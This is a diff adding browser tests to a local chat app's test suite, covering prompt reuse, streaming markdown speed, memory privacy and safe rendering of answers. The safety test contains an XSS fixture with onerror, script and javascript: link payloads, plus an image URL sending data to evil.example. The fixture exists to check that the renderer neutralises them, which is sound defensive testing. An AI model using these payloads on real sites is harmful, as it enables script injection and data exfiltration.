@@ -92,7 +92,7 @@ function uxIssues() {
     }
   }
   for (const el of document.querySelectorAll("body *")) {
-    if (!el.childNodes.length || !uxVisible(el) || el.closest("pre, .tbody, #tip, svg, table")) continue;
+    if (!el.childNodes.length || !uxVisible(el) || el.closest("pre, .tbody, #tip, svg, table, .sr")) continue;
     const own = [...el.childNodes].some(n => n.nodeType === 3 && n.textContent.trim());
     if (!own) continue;
     const cs = getComputedStyle(el);
@@ -338,4 +338,67 @@ tt("flow: rename a chat from the list (✎ or double-click), esc cancels", async
   await ttSleep(300); ttEq($("hlist").querySelector(`.hrow[data-id="${id}"] .t`).textContent, "Titlu nou ✨", "esc didn't cancel");
   ttOk(isFull, "esc in the rename box left the full window");
   await native("full", { on: false });
+});
+tt("speed: the prompt stays the same from one turn to the next (llama.cpp reuses the processed chat)", async () => {
+  await freshAll(); MEM.length = 0; MEM.push({ t: "Locuiesc în Cluj", at: 1 }, { t: "Prefer răspunsuri scurte", at: 2 });
+  await fakeLLM({ answer: "Primul răspuns." });
+  q.value = "cum e vremea la mine azi în detaliu?"; await send();
+  await fakeLLM({ answer: "Al doilea." });
+  q.value = "și pune în calendar o plimbare mâine"; state.web = 0;
+  q.value = "explică-mi pe scurt ce e un motor diesel"; await send();
+  const st = await (await fetch(API + "/__state")).json(), [a, b] = st.sent.slice(-2);
+  MEM.length = 0; saveMem();
+  ttEq(b[0].content, a[0].content, "system prompt changed between turns");
+  ttEq(JSON.stringify(b[1]), JSON.stringify(a[1]), "the first question was not re-sent exactly as before");
+  ttHas(JSON.stringify(a[1]), /Cluj/, "memory relevant to the first question missing");
+  ttNot(a[0].content, /Cluj|BACKGROUND/, "memory still in the system prompt");
+});
+tt("safety: HTML or scripts in an answer don't run and don't call out", async () => {
+  await freshAll(); window.__pwn = 0;
+  await fakeLLM({ answer: 'Test <img src=x onerror="window.__pwn=1"> <script>window.__pwn=2</script> [click](javascript:window.__pwn=3) ![x](https://evil.example/?d=secret) <a href="javascript:window.__pwn=4">a</a>' });
+  q.value = "test"; await send(); await ttSleep(300);
+  const ans = out.querySelector(".turn:last-child .ans");
+  ttEq(window.__pwn, 0, "code from the answer ran");
+  ttOk(!ans.querySelector("img, script, a[href^='javascript']"), "dangerous element rendered: " + ans.innerHTML.slice(0, 300));
+  ans.querySelectorAll("a").forEach(x => x.click()); await ttSleep(200);
+  ttEq(window.__pwn, 0, "a link ran code");
+});
+tt("speed: a long answer streams without re-rendering everything each frame", async () => {
+  await freshAll();
+  const para = k => `## Part ${k}\n\nThis is paragraph ${k} with **bold**, a [link](https://example.org/${k}) and some text to fill the line nicely.\n\n- item one\n- item two\n\n| a | b |\n|---|---|\n| ${k} | ${k * 2} |\n\n\`\`\`js\nlet x${k} = ${k};\n\`\`\`\n\n`;
+  const long = Array.from({ length: 70 }, (_, k) => para(k + 1)).join("");    // ~20 000 de caractere
+  await fakeLLM({ answer: long, chunk: 400 });
+  let worst = 0; const om = window.md; let inFrame = 0;
+  let depth = 0;
+  window.md = (t, s) => { if (depth) return om(t, s); depth++; const a = performance.now(); try { return om(t, s); } finally { inFrame += performance.now() - a; depth--; } };
+  const tick = () => { worst = Math.max(worst, inFrame); inFrame = 0; if (busy) requestAnimationFrame(tick); };
+  q.value = "long"; const p = send(); requestAnimationFrame(tick); await p; window.md = om;
+  const ans = out.querySelector(".turn:last-child .ans");
+  ttEq(ans.querySelectorAll("h2").length, 70, "final render incomplete");
+  const ref = document.createElement("div"); ref.innerHTML = md(long, []);
+  const full = ref.innerHTML, got = ans.innerHTML; let k = 0; while (k < full.length && full[k] === got[k]) k++;
+  ttOk(got === full, `final render differs from a full render at ${k}/${full.length}: got …${got.slice(k - 40, k + 80)}… want …${full.slice(k - 40, k + 80)}…`);
+  ttOk(worst < 8, `markdown took ${worst.toFixed(1)} ms in one frame`);
+  // un cadru spre finalul răspunsului: tot răspunsul refăcut (înainte) vs doar blocul în curs (acum), cu layout inclus
+  const box = document.createElement("div"); box.className = "ans"; ans.after(box);
+  const cut = long.length - 300, frame = f => { const a = performance.now(); f(); void box.offsetHeight; return performance.now() - a; };
+  let oldMs = 0, newMs = 0; const st = mdStream();
+  for (let k = 0; k < 5; k++) oldMs += frame(() => { box.innerHTML = md(long.slice(0, cut + k * 40), []); });
+  box.innerHTML = ""; st.paint(box, long.slice(0, cut), []);
+  for (let k = 0; k < 5; k++) newMs += frame(() => st.paint(box, long.slice(0, cut + k * 40), []));
+  box.remove();
+  ttOk(newMs < oldMs, `incremental (${(newMs / 5).toFixed(2)} ms) not faster than full (${(oldMs / 5).toFixed(2)} ms)`);
+  return `markdown per frame ≤ ${worst.toFixed(1)} ms · one frame near the end of a 30k-char answer: ${(oldMs / 5).toFixed(2)} ms before → ${(newMs / 5).toFixed(2)} ms now`;
+}, { timeout: 120 });
+tt("privacy: memory facts sent beside a question never reach a web search query", async () => {
+  await freshAll(); MEM.length = 0; MEM.push({ t: "Numele meu e Zamfir Testescu", at: 1 });
+  await fakeLLM({ answer: "Salut, Zamfir.", aux: "query" });
+  q.value = "cum mă cheamă pe mine?"; state.web = 0; await send();
+  let seen = "";
+  const of = window.fetch;
+  window.fetch = (u, o) => { if (/completions/.test(u) && o?.body && !JSON.parse(o.body).stream) seen += o.body; return of(u, o); };
+  try { state.web = 1; await fakeLLM({ answer: "Ok.", aux: "vremea azi" }); q.value = "și cum e vremea azi?"; await send(); }
+  finally { window.fetch = of; MEM.length = 0; saveMem(); state.web = 0; }
+  ttOk(seen.length > 0, "no helper call was made");
+  ttNot(seen, /Testescu|NOTE FROM THE APP/, "memory reached a helper/search call");
 });
